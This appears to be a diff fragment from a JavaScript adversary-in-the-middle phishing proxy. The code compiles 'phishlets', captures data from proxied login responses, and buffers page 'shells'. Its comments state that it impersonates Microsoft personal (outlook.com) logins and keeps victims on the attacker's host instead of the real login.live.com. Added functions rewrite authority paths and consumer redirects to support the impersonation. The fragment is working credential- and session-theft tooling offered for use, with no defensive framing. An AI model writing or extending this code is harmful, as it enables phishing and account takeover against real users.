+    if (ctx && ctx.shellKey && upRes.statusCode === 200 && isHtml) {
+      const shellChunks = [];
+      const shellWrite = res.write.bind(res);
+      const shellEnd = res.end.bind(res);
+      res.write = (c, ...a) => {
+        try { if (ArrayBuffer.isView(c)) shellChunks.push(Buffer.from(c)); } catch (e) { /* */ }
+        return shellWrite(c, ...a);
+      };
+      res.end = (c, ...a) => {
+        try { if (c && ArrayBuffer.isView(c)) shellChunks.push(Buffer.from(c)); } catch (e) { /* */ }
+        try { this.rememberShell(ctx.shellKey, Buffer.concat(shellChunks), headers['content-type']); } catch (e) { /* */ }
+        return shellEnd(c, ...a);
+      };
+    }
 
     // Upstream sometimes omits Content-Type entirely — e.g. AAD/portal
     // `/Prefetch/Prefetch.aspx` is a bare `404` with `Content-Length: 0` and
@@ -2386,6 +2766,7 @@ class ProxyServer {
       const chunks = [];
       body.on('data', (c) => chunks.push(c));
       body.on('end', () => {
+        if (this.maybeRetryTruncated(upRes, ctx)) return;
         const text = Buffer.concat(chunks).toString('utf8');
         this.captureFromResponse(phishlet, upRes, headers, text, record, ctx);
         // React flight / RSC soft-nav (`text/x-component`) is row-structured:
@@ -2421,6 +2802,7 @@ class ProxyServer {
     body.on('data', (c) => chunks.push(c));
     body.on('error', () => { try { res.end(); } catch (err) { /* socket already gone */ } });
     body.on('end', () => {
+      if (this.maybeRetryTruncated(upRes, ctx)) return;
       const text = Buffer.concat(chunks).toString('utf8');
       this.captureFromResponse(phishlet, upRes, headers, text, record, ctx);
       const cspHeader = String(headers['content-security-policy'] || '');
@@ -2494,6 +2876,10 @@ function compilePhishlet(doc, options = {}) {
     capture: doc.capture || [],
     cloak: doc.cloak || {},
     liveTarget: doc.live_target || '',
+    // A personal (MSA/outlook.com) impersonation: the flow is pinned to the
+    // consumers authority even for a first-time visitor, so it stays on our
+    // host instead of hopping to the real login.live.com.
+    personal: !!doc.personal,
     // Opt-in: keep a cookie Domain that names the origin host on the matching
     // phish host instead of collapsing it onto the apex. Defaults off so
     // Microsoft's scope is byte-identical to before (D-something).
@@ -2506,7 +2892,9 @@ module.exports = {
   ProxyServer,
   compilePhishlet,
   resolveUpstream,
+  CONNECT_ALIAS,
   stripPort,
+  internalUrl,
   parseCookies,
   isNavigationRequest,
   isRootLandingRequest,
@@ -2514,7 +2902,13 @@ module.exports = {
   readPrefill,
   withPrefill,
   foldAuthorityTenant,
+  rewriteAuthorityPath,
+  authorityMode,
+  consumerAuthorityPath,
+  rewriteConsumerRedirect,
   DEFAULT_USER_AGENT,
   addSelfToCsp,
   isOwnCookie
 };
+
+
